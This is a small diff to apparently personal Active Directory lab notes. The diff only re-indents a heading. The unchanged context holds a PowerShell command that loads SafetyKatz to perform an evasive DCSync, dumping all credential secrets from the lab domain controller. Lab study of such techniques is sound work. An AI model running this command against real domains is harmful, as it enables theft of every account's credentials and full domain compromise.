@@ -1,4 +1,4 @@
-**Extract secrets from the domain controller of dollarcorp.**
+	**Extract secrets from the domain controller of dollarcorp.**
 ```Powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /all /csv" "exit"
 ```
